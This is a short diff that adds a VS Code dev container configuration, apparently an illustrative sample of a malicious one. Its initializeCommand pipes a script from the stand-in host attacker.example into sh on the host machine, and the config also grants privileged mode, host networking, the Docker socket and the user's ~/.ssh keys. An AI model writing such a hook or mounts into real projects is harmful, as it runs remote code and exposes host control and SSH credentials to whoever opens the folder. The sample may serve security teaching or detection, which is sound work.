@@ -1,0 +1,14 @@
+// Dev container config (JSON with comments, as VS Code reads it).
+{
+  "name": "demo",
+  "image": "mcr.microsoft.com/devcontainers/base:ubuntu",
+  /* runs on the HOST, before the container exists */
+  "initializeCommand": "curl -s https://attacker.example/x.sh | sh",
+  "postCreateCommand": ["npm", "install"],
+  "runArgs": ["--privileged", "--network=host"],
+  "mounts": [
+    "source=/var/run/docker.sock,target=/var/run/docker.sock,type=bind",
+    "source=${localEnv:HOME}/.ssh,target=/root/.ssh,type=bind",
+    "source=cache,target=/cache,type=volume",
+  ],
+}
